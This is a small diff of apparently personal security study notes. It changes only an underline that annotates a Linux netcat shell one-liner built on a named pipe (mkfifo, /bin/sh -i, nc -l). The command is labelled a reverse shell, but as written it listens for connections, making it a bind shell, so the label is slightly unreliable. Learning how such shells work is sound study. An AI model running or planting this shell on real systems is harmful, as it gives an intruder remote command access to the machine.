@@ -24,4 +24,4 @@ protection from attack:
 Reverse Shell: the listener is the attacker machine
 - (in linux)
 - rm -f /tmp/fifo; mkfifo /tmp/fifo; cat /tmp/fifo | /bin/sh -i 2>&1 | nc -l [port number]> /tmp/fifo
-__________________________________________________________________^ redirect std. error to std. out  
+_______________________________________________________________^ redirect std. error to std. out  
